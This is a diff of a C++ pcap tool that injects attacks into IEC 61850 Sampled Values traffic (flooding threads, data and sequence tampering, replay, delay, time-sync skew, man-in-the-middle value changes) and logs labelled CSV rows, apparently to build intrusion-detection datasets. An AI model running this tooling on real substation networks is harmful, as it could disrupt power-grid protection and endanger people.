@@ -14,12 +14,18 @@ struct AttackVariant {
     std::string label;
 };
 
+struct DelayedFrame {
+    std::chrono::high_resolution_clock::time_point release_at;
+    std::vector<uint8_t> frame;
+    CsvRow csv_row;
+};
+
 struct RandomRuntime {
     std::deque<std::vector<uint8_t>> replay_buffer;
     std::vector<std::vector<uint8_t>> replay_snapshot;
     size_t replay_cursor = 0;
     bool replay_snapshot_taken = false;
-    std::deque<std::pair<std::chrono::high_resolution_clock::time_point, std::vector<uint8_t>>> delay_queue;
+    std::deque<DelayedFrame> delay_queue;
     int dm_pkt = 0;
     std::vector<size_t> dm_channels = random_channel_subset();
     int drop_rem = 5;
@@ -29,57 +35,97 @@ struct RandomRuntime {
     std::optional<std::array<uint8_t, 6>> spoof_mac;
 };
 
-static std::vector<AttackVariant> build_attack_pool() {
-    std::vector<AttackVariant> attacks;
+// ── Attack bag: each scenario is equally likely ────────────────────────────
+static std::vector<Scenario> g_attack_bag = {
+    // Scenario::DATA_MANIPULATION,
+    Scenario::DENIAL_OF_SERVICE,
+    // Scenario::FALSE_INJECTION,
+    // Scenario::REPLAY,
+    Scenario::PACKET_FLOODING,
+    // Scenario::TIME_SYNC_ATTACK,
+    // Scenario::MSG_SUPPRESSION,
+    // Scenario::DELAY,
+    // Scenario::SEQUENCE_MANIPULATION,
+    // Scenario::MAN_IN_THE_MIDDLE, 
+    // Scenario::MAC_ARP_FLOODING,
+};
 
-    attacks.push_back({Scenario::DATA_MANIPULATION, "scale", "dm_scale"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "offset", "dm_offset"});
-    // attacks.push_back({Scenario::DATA_MANIPULATION, "zero", "dm_zero"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "negate", "dm_negate"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "noise", "dm_noise"});
-    // attacks.push_back({Scenario::DATA_MANIPULATION, "force_max", "dm_force_max"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "fault_simulation", "dm_fault"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "step", "dm_step"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "ramp", "dm_ramp"});
-    // attacks.push_back({Scenario::DATA_MANIPULATION, "fake_sine", "dm_fake_sine"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "phase_shift", "dm_phase_shift"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "harmonic_injection", "dm_harmonic"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "phase_swap_ab", "dm_swap_ab"});
-    attacks.push_back({Scenario::DATA_MANIPULATION, "phase_swap_ac", "dm_swap_ac"});
+// ── Modes + labels for multi-mode scenarios ───────────────────────────────
+// Scenarios not listed here have no mode (empty string) and derive label
+// from scenario_default_label().
+static const std::unordered_map<Scenario, std::vector<std::pair<std::string, std::string>>> g_scenario_modes = {
+    { Scenario::DATA_MANIPULATION, {
+        {"scale", "dm_scale"},
+        {"offset", "dm_offset"},
+        // {"zero", "dm_zero"},
+        {"negate", "dm_negate"},
+        {"noise", "dm_noise"},
+        // {"force_max", "dm_force_max"},
+        {"fault_simulation", "dm_fault"},
+        {"step", "dm_step"},
+        {"ramp", "dm_ramp"},
+        {"phase_shift", "dm_phase_shift"},
+        // {"fake_sine", "dm_fake_sine"},
+        {"harmonic_injection", "dm_harmonic"},
+        {"phase_swap_ab", "dm_swap_ab"},
+        {"phase_swap_ac", "dm_swap_ac"},
+    }},
+    { Scenario::DENIAL_OF_SERVICE, {
+        {"valid_sv_flood", "dos_valid"},
+        {"zero_value_flood", "dos_zero"},
+        {"extreme_value_flood", "dos_extreme"},
+    }},
+    { Scenario::REPLAY, {
+        {"cycle", "replay"},
+    }},
+    { Scenario::DELAY, {
+        {"fixed", "delay"},
+    }},
+    { Scenario::SEQUENCE_MANIPULATION, {
+        // {"rollback", "seq_rollback"},
+        {"jump", "seq_jump"},
+        {"zero", "seq_zero"},
+        {"random", "seq_random"},
+        {"max", "seq_max"},
+    }},
+    { Scenario::MAN_IN_THE_MIDDLE, {
+        {"scale", "mitm_scale"},
+        {"offset", "mitm_offset"},
+        {"negate", "mitm_negate"},
+        {"noise", "mitm_noise"},
+        {"phase_shift", "mitm_phase_shift"},
+    }},
+};
 
-    attacks.push_back({Scenario::DENIAL_OF_SERVICE, "valid_sv_flood", "dos_valid"});
-    attacks.push_back({Scenario::DENIAL_OF_SERVICE, "zero_value_flood", "dos_zero"});
-    attacks.push_back({Scenario::DENIAL_OF_SERVICE, "extreme_value_flood", "dos_extreme"});
+static std::string scenario_default_label(Scenario s) {
+    switch (s) {
+        case Scenario::FALSE_INJECTION:   return "false_injection";
+        case Scenario::PACKET_FLOODING:   return "packet_flooding";
+        case Scenario::TIME_SYNC_ATTACK:  return "time_sync";
+        case Scenario::MSG_SUPPRESSION:   return "msg_suppression";
+        case Scenario::MAC_ARP_FLOODING:  return "mac_arp";
+        case Scenario::NONE:             return "normal";
+        default: return "";
+    }
+}
 
-    attacks.push_back({Scenario::FALSE_INJECTION, "", "false_injection"});
-    attacks.push_back({Scenario::REPLAY, "cycle", "replay"});
-    attacks.push_back({Scenario::PACKET_FLOODING, "", "packet_flooding"});
-    attacks.push_back({Scenario::TIME_SYNC_ATTACK, "", "time_sync"});
-    // attacks.push_back({Scenario::MAC_ARP_FLOODING, "", "mac_arp"});
-    attacks.push_back({Scenario::MSG_SUPPRESSION, "", "msg_suppression"});
-    attacks.push_back({Scenario::DELAY, "fixed", "delay"});
-
-    attacks.push_back({Scenario::SEQUENCE_MANIPULATION, "rollback", "seq_rollback"});
-    attacks.push_back({Scenario::SEQUENCE_MANIPULATION, "jump", "seq_jump"});
-    attacks.push_back({Scenario::SEQUENCE_MANIPULATION, "zero", "seq_zero"});
-    attacks.push_back({Scenario::SEQUENCE_MANIPULATION, "random", "seq_random"});
-
-    attacks.push_back({Scenario::MAN_IN_THE_MIDDLE, "scale", "mitm_scale"});
-    attacks.push_back({Scenario::MAN_IN_THE_MIDDLE, "offset", "mitm_offset"});
-    attacks.push_back({Scenario::MAN_IN_THE_MIDDLE, "negate", "mitm_negate"});
-    attacks.push_back({Scenario::MAN_IN_THE_MIDDLE, "noise", "mitm_noise"});
-    attacks.push_back({Scenario::MAN_IN_THE_MIDDLE, "phase_shift", "mitm_phase_shift"});
-
-    return attacks;
+static AttackVariant pick_random_attack() {
+    Scenario s = g_attack_bag[static_cast<size_t>(rand_int(0, static_cast<int>(g_attack_bag.size()) - 1))];
+    auto it = g_scenario_modes.find(s);
+    if (it != g_scenario_modes.end() && !it->second.empty()) {
+        int idx = rand_int(0, static_cast<int>(it->second.size()) - 1);
+        return {s, it->second[idx].first, it->second[idx].second};
+    }
+    return {s, "", scenario_default_label(s)};
 }
 
 static double attack_duration_sec(const AttackVariant& atk) {
     switch (atk.scenario) {
-        case Scenario::DENIAL_OF_SERVICE:   return rand_real(0.025, 0.06);
-        case Scenario::PACKET_FLOODING:     return rand_real(0.03, 0.08);
+        case Scenario::DENIAL_OF_SERVICE:   return rand_real(0.5, 2);
+        case Scenario::PACKET_FLOODING:     return rand_real(0.5, 2);
         // case Scenario::MAC_ARP_FLOODING:    return rand_real(0.025, 0.06);
-        case Scenario::MSG_SUPPRESSION:     return rand_real(0.5, 1.5);
-        default: return rand_real(0.3, 0.6);
+        case Scenario::MSG_SUPPRESSION:     return rand_real(0.5, 4);
+        default: return rand_real(1, 2);
     }
 }
 
@@ -155,25 +201,6 @@ static void process_attack_packet(const AttackVariant& atk, const Config& cfg,
 
     } else if (atk.scenario == Scenario::DENIAL_OF_SERVICE) {
         drop_original = true;
-        int burst = rand_int(3, 20);
-        int cur_smp_cnt = fields.apdu.smpCnt >= 0 ? fields.apdu.smpCnt : 0;
-        for (int i = 0; i < burst; ++i) {
-            std::vector<float> vals(8, 0.0f);
-            std::vector<uint8_t> frame;
-            if (atk.mode == "zero_value_flood") {
-                frame = build_l2_frame_from_fields(fields, vals, cur_smp_cnt);
-            } else if (atk.mode == "extreme_value_flood") {
-                vals.assign(8, 99999.0f);
-                frame = build_l2_frame_from_fields(fields, vals, cur_smp_cnt);
-            } else {
-                float v = random_choice(std::vector<float>{100.0f, 141.4f, 99999.0f});
-                vals.assign(8, v);
-                frame = build_l2_frame_from_fields(fields, vals, cur_smp_cnt);
-            }
-            csv_samples = vals;
-            *csv_row_samples = &csv_samples;
-            out_frames.push_back(std::move(frame));
-        }
 
     } else if (atk.scenario == Scenario::FALSE_INJECTION) {
         drop_original = true;
@@ -222,25 +249,18 @@ static void process_attack_packet(const AttackVariant& atk, const Config& cfg,
     } else if (atk.scenario == Scenario::SEQUENCE_MANIPULATION) {
         int cur = (std::max)(0, fields.apdu.smpCnt);
         int next = cur;
-        if (atk.mode == "rollback") next = (cur - rollback_offset + SV_WRAP_DEFAULT) % SV_WRAP_DEFAULT;
-        else if (atk.mode == "jump") next = (cur + rand_int(50, 500)) % SV_WRAP_DEFAULT;
+        // if (atk.mode == "rollback") next = (cur - rollback_offset + SV_WRAP_DEFAULT) % SV_WRAP_DEFAULT;
+        if (atk.mode == "jump") next = (cur + rand_int(50, 500)) % SV_WRAP_DEFAULT;
         else if (atk.mode == "zero") next = 0;
         else if (atk.mode == "random") next = rand_int(0, SV_WRAP_DEFAULT - 1);
+        else if (atk.mode == "max") next = SV_WRAP_DEFAULT - 1;
         auto frame = fields.frame;
         if (!patch_smp_cnt(frame, fields, next))
             frame = build_l2_frame_from_fields(fields, samples_from_fields(fields), next);
         out_frames.push_back(std::move(frame));
 
     } else if (atk.scenario == Scenario::PACKET_FLOODING) {
-        out_frames.push_back(fields.frame);
-        int burst = rand_int(4, 12);
-        for (int i = 1; i <= burst; ++i) {
-            int cnt = (fields.apdu.smpCnt + i) % SV_WRAP_DEFAULT;
-            auto dup = fields.frame;
-            if (!patch_smp_cnt(dup, fields, cnt))
-                dup = build_l2_frame_from_fields(fields, samples_from_fields(fields), cnt);
-            out_frames.push_back(std::move(dup));
-        }
+        drop_original = true;
 
     } else if (atk.scenario == Scenario::TIME_SYNC_ATTACK) {
         drop_original = true;
@@ -249,7 +269,8 @@ static void process_attack_packet(const AttackVariant& atk, const Config& cfg,
         if (!patch_smp_synch(frame, fields, synch))
             frame = build_l2_frame_from_fields(fields, samples_from_fields(fields),
                 fields.apdu.smpCnt, std::nullopt, synch);
-        patch_refr_tm(frame, fields, rand_int(1, 2), true);
+        int skew_ms = rand_int(1, 2);
+        patch_refr_tm(frame, fields, skew_ms, true);
         out_frames.push_back(std::move(frame));
 
     } else if (atk.scenario == Scenario::MSG_SUPPRESSION) {
@@ -280,27 +301,59 @@ static void process_attack_packet(const AttackVariant& atk, const Config& cfg,
 
     } else if (atk.scenario == Scenario::DELAY) {
         drop_original = true;
-        rt.delay_queue.emplace_back(
+        CsvRow delay_row = make_csv_row(fields, atk.label);
+        rt.delay_queue.push_back({
             std::chrono::high_resolution_clock::now() + std::chrono::milliseconds(cfg.delay_ms),
-            fields.frame);
+            fields.frame,
+            std::move(delay_row)});
         auto now = std::chrono::high_resolution_clock::now();
-        while (!rt.delay_queue.empty() && rt.delay_queue.front().first <= now) {
-            out_frames.push_back(rt.delay_queue.front().second);
+        while (!rt.delay_queue.empty() && rt.delay_queue.front().release_at <= now) {
+            out_frames.push_back(std::move(rt.delay_queue.front().frame));
             rt.delay_queue.pop_front();
         }
     }
 }
 
-static void run_random_attacker(const Config& cfg, bool cycle_all) {
+static std::string classify_scenario(Scenario s, bool attack) {
+    if (!attack) return "Normal";
+    switch (s) {
+        case Scenario::FALSE_INJECTION:
+        case Scenario::MAN_IN_THE_MIDDLE:
+        case Scenario::DATA_MANIPULATION:
+            return "Manipulation";
+        case Scenario::DENIAL_OF_SERVICE:
+        case Scenario::PACKET_FLOODING:
+            return "Traffic";
+        case Scenario::REPLAY:
+        case Scenario::DELAY:
+        case Scenario::MSG_SUPPRESSION:
+        case Scenario::TIME_SYNC_ATTACK:
+        case Scenario::SEQUENCE_MANIPULATION:
+            return "Timing/Protocol";
+        case Scenario::NONE:
+        case Scenario::EAVESDROPPING:
+            return "Normal";
+        default:
+            return "";
+    }
+}
+
+static void run_random_attacker(const Config& cfg, bool cycle_all, bool no_attack) {
     std::signal(SIGINT, on_sigint);
 
-    auto attacks = build_attack_pool();
-    std::cout << "[random] attack variants: " << attacks.size() << "\n";
+    std::cout << "[random] attack scenarios in bag: " << g_attack_bag.size() << "\n";
 
     char errbuf[PCAP_ERRBUF_SIZE];
     pcap_t* forward_handle = pcap_open_live(cfg.forward_iface.c_str(), 65535, 1, 1, errbuf);
     if (!forward_handle) {
         std::cerr << "[error] forward device: " << errbuf << "\n";
+        return;
+    }
+
+    pcap_t* flood_handle = pcap_open_live(cfg.forward_iface.c_str(), 65535, 1, 1, errbuf);
+    if (!flood_handle) {
+        std::cerr << "[error] flood device: " << errbuf << "\n";
+        pcap_close(forward_handle);
         return;
     }
 
@@ -311,6 +364,7 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
     if (!capture_handle) {
         std::cerr << "[error] capture device: " << errbuf << "\n";
         pcap_close(forward_handle);
+        pcap_close(flood_handle);
         return;
     }
 
@@ -320,15 +374,10 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
     uint64_t total_captured = 0, total_forwarded = 0, total_dropped = 0, total_parse_errors = 0;
     uint64_t cycle_idx = 0;
 
-    auto pick_attack = [&](uint64_t idx) -> const AttackVariant& {
-        if (cycle_all)
-            return attacks[idx % attacks.size()];
-        else
-            return attacks[static_cast<size_t>(rand_int(0, static_cast<int>(attacks.size()) - 1))];
-    };
-
-    uint64_t attack_idx = 0;
-    auto current = pick_attack(attack_idx);
+    if (no_attack) {
+        g_attack_bag = {Scenario::NONE};
+    }
+    AttackVariant current = pick_random_attack();
     bool in_attack = false;
     reset_attack_state(rt, current);
 
@@ -341,6 +390,112 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
     std::unordered_map<std::string, uint64_t> per_attack_stats;
 
     std::cout << "[random] initial: NORMAL (" << std::fixed << std::setprecision(2) << normal_duration << "s)\n";
+
+    // ── Flood thread infrastructure (DoS / PacketFlooding) ──────────────
+    std::thread flood_thread;
+    std::atomic<bool> flood_active{false};
+    bool prev_flood_active = false;
+    struct { std::mutex mtx; L2Fields fields; bool valid = false; } flood_template;
+
+    auto start_dos_flood = [&]() {
+        std::string mode = current.mode;
+        std::string scen_name = scenario_name(current.scenario);
+        flood_thread = std::thread([&, mode, scen_name]() {
+            int local_smp = 0;
+            CsvRow row;
+            row.source = cfg.src_mac;
+            row.destination = cfg.dst_mac;
+            row.type = "0x88ba";
+            row.appId = std::to_string(cfg.app_id);
+            row.confRev = "1";
+            row.smpSynch = "2";
+            row.smpRate = std::to_string(cfg.smp_rate);
+            row.attack = scen_name;
+            row.classification = "Traffic";
+            auto next = std::chrono::steady_clock::now();
+            while (flood_active) {
+                std::vector<uint8_t> frame;
+                std::vector<float> vals(8, 0.0f);
+                int cur_smp = local_smp;
+                if (mode == "zero_value_flood") {
+                } else if (mode == "extreme_value_flood") {
+                    vals.assign(8, 99999.0f);
+                } else {
+                    float value = random_choice(std::vector<float>{100.0f, 141.4f, 99999.0f});
+                    vals.assign(8, value);
+                }
+                frame = build_synthetic_frame(cfg.src_mac, cfg.dst_mac, cfg.app_id,
+                                              cur_smp, vals,
+                                              SV_ETHERTYPE, cfg.sv_id, cfg.dat_set, cfg.smp_rate);
+                local_smp = (local_smp + 1) % SV_WRAP_DEFAULT;
+                row.length = std::to_string(frame.size());
+                row.svID = cfg.sv_id;
+                row.datSet = cfg.dat_set;
+                row.smpCnt = std::to_string(cur_smp);
+                row.refrTm = timestamp_to_string(current_timestamp_float());
+                for (size_t j = 0; j < 8; ++j)
+                    row.channels[j] = j < vals.size() ? float_to_string(vals[j]) : "0.000";
+                send_frame(flood_handle, frame, logger.get(), row);
+                next += std::chrono::microseconds(100);
+                std::this_thread::sleep_until(next);
+            }
+        });
+    };
+
+    auto start_packet_flood = [&]() {
+        std::lock_guard<std::mutex> lk(flood_template.mtx);
+        L2Fields tmpl = flood_template.fields;
+        bool valid = flood_template.valid;
+        std::string scen_name = scenario_name(current.scenario);
+        flood_thread = std::thread([&, tmpl, valid, scen_name]() {
+            if (!valid) return;
+            int cnt = tmpl.apdu.smpCnt;
+            CsvRow base_row;
+            base_row.source = tmpl.src_mac;
+            base_row.destination = tmpl.dst_mac;
+            base_row.type = "0x88ba";
+            base_row.appId = std::to_string(tmpl.app_id);
+            base_row.length = std::to_string(tmpl.frame.size());
+            base_row.svID = tmpl.apdu.svID;
+            base_row.datSet = tmpl.apdu.datSet;
+            base_row.confRev = value_or_na(tmpl.apdu.confRev);
+            base_row.smpSynch = value_or_na(tmpl.apdu.smpSynch);
+            base_row.smpRate = value_or_na(tmpl.apdu.smpRate);
+            base_row.attack = scen_name;
+            base_row.classification = "Traffic";
+            for (size_t i = 0; i < base_row.channels.size(); ++i)
+                base_row.channels[i] = i < tmpl.apdu.samples.size() ? float_to_string(tmpl.apdu.samples[i]) : "N/A";
+            auto next = std::chrono::steady_clock::now();
+            while (flood_active) {
+                cnt = (cnt + 1) % SV_WRAP_DEFAULT;
+                auto ts_bytes = make_timestamp_hires();
+                L2Fields mod = tmpl;
+                mod.apdu.smpCnt = cnt;
+                mod.apdu.refrTm_bytes = ts_bytes;
+                auto dup = build_l2_frame_from_fields(mod, samples_from_fields(tmpl), cnt);
+                uint32_t secs = (static_cast<uint32_t>(ts_bytes[0]) << 24) |
+                                (static_cast<uint32_t>(ts_bytes[1]) << 16) |
+                                (static_cast<uint32_t>(ts_bytes[2]) <<  8) |
+                                 static_cast<uint32_t>(ts_bytes[3]);
+                uint32_t frac24 = (static_cast<uint32_t>(ts_bytes[4]) << 16) |
+                                  (static_cast<uint32_t>(ts_bytes[5]) <<  8) |
+                                   static_cast<uint32_t>(ts_bytes[6]);
+                double ts = static_cast<double>(secs) + static_cast<double>(frac24) / 16777216.0;
+                CsvRow copy_row = base_row;
+                copy_row.smpCnt = std::to_string(cnt);
+                copy_row.refrTm = timestamp_to_string(ts);
+                copy_row.length = std::to_string(dup.size());
+                send_frame(flood_handle, dup, logger.get(), copy_row);
+                next += std::chrono::microseconds(100);
+                std::this_thread::sleep_until(next);
+            }
+        });
+    };
+
+    auto stop_flood = [&]() {
+        flood_active = false;
+        if (flood_thread.joinable()) flood_thread.join();
+    };
 
     while (g_running) {
         struct pcap_pkthdr* pkt_header = nullptr;
@@ -360,24 +515,65 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
             continue;
         }
 
+        // Update flood template for packet flooding
+        {
+            std::lock_guard<std::mutex> lk(flood_template.mtx);
+            flood_template.fields = fields;
+            flood_template.valid = true;
+        }
+
         auto now = std::chrono::high_resolution_clock::now();
         double phase_elapsed = std::chrono::duration<double>(now - phase_start).count();
 
         // ── Phase transitions (check BEFORE processing packet) ──────────
         if (!in_attack && phase_elapsed >= normal_duration) {
+            if (prev_flood_active) {
+                stop_flood();
+                prev_flood_active = false;
+            }
             in_attack = true;
-            if (cycle_all) current = attacks[cycle_idx % attacks.size()];
-            else current = attacks[static_cast<size_t>(rand_int(0, static_cast<int>(attacks.size()) - 1))];
-            if (cycle_all) ++cycle_idx;
+            if (cycle_all) {
+                Scenario s = g_attack_bag[cycle_idx % g_attack_bag.size()];
+                auto it = g_scenario_modes.find(s);
+                if (it != g_scenario_modes.end() && !it->second.empty()) {
+                    int midx = rand_int(0, static_cast<int>(it->second.size()) - 1);
+                    current = {s, it->second[midx].first, it->second[midx].second};
+                } else {
+                    current = {s, "", scenario_default_label(s)};
+                }
+                ++cycle_idx;
+            } else {
+                current = pick_random_attack();
+            }
             reset_attack_state(rt, current);
             atk_duration = attack_duration_sec(current);
             phase_start = now;
             std::cout << "[attack] " << current.label << "  (" << std::fixed << std::setprecision(2) << atk_duration << "s)\n";
+            if (current.scenario == Scenario::DENIAL_OF_SERVICE || current.scenario == Scenario::PACKET_FLOODING) {
+                flood_active = true;
+                if (current.scenario == Scenario::DENIAL_OF_SERVICE)
+                    start_dos_flood();
+                else
+                    start_packet_flood();
+                prev_flood_active = true;
+            }
             continue;
         }
         if (in_attack && phase_elapsed >= atk_duration) {
+            bool was_flood = prev_flood_active;
+            if (prev_flood_active) {
+                stop_flood();
+                prev_flood_active = false;
+            }
+            if (was_flood) {
+                struct pcap_pkthdr* dhdr;
+                const uint8_t* ddata;
+                int drain = 0;
+                while (pcap_next_ex(capture_handle, &dhdr, &ddata) > 0 && drain < 5000)
+                    ++drain;
+            }
             in_attack = false;
-            normal_duration = rand_real(0.15, 0.3);
+            normal_duration = rand_real(1.5, 3.0);
             phase_start = now;
             rt.delay_queue.clear();
             std::cout << "[normal] gap (" << std::fixed << std::setprecision(2) << normal_duration << "s)\n";
@@ -391,7 +587,7 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
         std::vector<float> csv_samples;
         const std::vector<float>* csv_row_samples = &fields.apdu.samples;
 
-        if (!in_attack) {
+        if (!in_attack || current.scenario == Scenario::NONE) {
             attack_label = "normal";
             process_normal_packet(fields, out_frames, rt);
         } else {
@@ -405,12 +601,14 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
             continue;
         }
 
+        std::string classification = classify_scenario(current.scenario, in_attack);
         for (const auto& frame : out_frames) {
             std::string label = rt.per_frame_label.empty() ? attack_label : rt.per_frame_label;
             rt.per_frame_label.clear();
             CsvRow row;
             if (!make_csv_row_from_packet(frame.data(), frame.size(), label, row))
                 row = make_csv_row(fields, label, *csv_row_samples);
+            row.classification = classification;
             if (send_frame(forward_handle, frame, logger.get(), row)) {
                 ++total_forwarded;
                 if (in_attack) per_attack_stats[current.label]++;
@@ -428,12 +626,14 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
                       << " fwd=" << total_forwarded
                       << " drop=" << total_dropped
                       << " parse_err=" << total_parse_errors
-                      << (cycle_all ? (" cycle=" + std::to_string(cycle_idx) + "/" + std::to_string(attacks.size())) : "")
+                       << (cycle_all ? (" cycle=" + std::to_string(cycle_idx) + "/" + std::to_string(g_attack_bag.size())) : "")
                       << "\n";
             last_status = now;
         }
     }
 
+    stop_flood();
+    pcap_close(flood_handle);
     pcap_close(capture_handle);
     pcap_close(forward_handle);
     if (logger) logger->stop();
@@ -442,7 +642,7 @@ static void run_random_attacker(const Config& cfg, bool cycle_all) {
     std::cout << "captured=" << total_captured << " forwarded=" << total_forwarded
               << " dropped=" << total_dropped << " parse_errors=" << total_parse_errors << "\n";
     if (cycle_all)
-        std::cout << "cycle completed: " << cycle_idx << "/" << attacks.size() << " attacks\n";
+        std::cout << "cycle completed: " << cycle_idx << "/" << g_attack_bag.size() << " scenarios\n";
     std::cout << "Per-attack stats:\n";
     for (auto& [label, count] : per_attack_stats)
         std::cout << "  " << label << ": " << count << " pkts\n";
@@ -457,7 +657,7 @@ void print_random_usage() {
     std::cout << "Usage: random_attacker [options]\n"
               << "  --iface <device>           Capture interface\n"
               << "  --forward-iface <device>   Forward interface\n"
-              << "  --cycle-all                Iterate through every attack variant once (random order)\n"
+               << "  --cycle-all                Iterate through every attack scenario once (random mode each)\n"
               << "  --packet-csv <path>        CSV output path\n"
               << "  --csv-queue-size <n>       Max queued CSV packets\n"
               << "  --delay-ms <n>             Delay attack latency (default: 50)\n"
@@ -466,7 +666,8 @@ void print_random_usage() {
               << "  --freq-hz <hz>             Grid frequency (default: 50)\n"
               << "  --phase-shift-deg <deg>    Phase shift angle (default: 30)\n"
               << "  --harmonic-frac <frac>     Harmonic fraction (default: 0.3)\n"
-              << "  --no-csv                   Disable CSV logging\n"
+               << "  --no-attack                No-op mode: forward all packets as normal (useful for baselines)\n"
+               << "  --no-csv                   Disable CSV logging\n"
               << "  --list-interfaces          List Npcap interfaces\n"
               << "  --help                     This help\n"
               << "\n"
@@ -477,6 +678,7 @@ int main(int argc, char* argv[]) {
     Config cfg;
     cfg.csv_path = "sv_random.csv";
     bool cycle_all = false;
+    bool no_attack = false;
 
     for (int i = 1; i < argc; ++i) {
         std::string arg = argv[i];
@@ -491,6 +693,7 @@ int main(int argc, char* argv[]) {
         else if (arg == "--freq-hz" && i + 1 < argc) cfg.freq_hz = std::stod(argv[++i]);
         else if (arg == "--phase-shift-deg" && i + 1 < argc) cfg.phase_shift_deg = std::stod(argv[++i]);
         else if (arg == "--harmonic-frac" && i + 1 < argc) cfg.harmonic_frac = std::stod(argv[++i]);
+        else if (arg == "--no-attack") no_attack = true;
         else if (arg == "--no-csv") cfg.enable_csv = false;
         else if (arg == "--csv") cfg.enable_csv = true;
         else if (arg == "--list-interfaces") {
@@ -514,10 +717,10 @@ int main(int argc, char* argv[]) {
     std::cout << "Random Attacker\n"
               << "  capture: " << cfg.capture_iface << "\n"
               << "  forward: " << cfg.forward_iface << "\n"
-              << "  mode: " << (cycle_all ? "cycle-all (each variant once)" : "random") << "\n"
+              << "  mode: " << (cycle_all ? "cycle-all (each scenario once)" : "random") << "\n"
               << "  csv: " << (cfg.enable_csv ? cfg.csv_path : "disabled") << "\n"
               << "Press Ctrl+C to stop.\n";
 
-    run_random_attacker(cfg, cycle_all);
+    run_random_attacker(cfg, cycle_all, no_attack);
     return 0;
 }
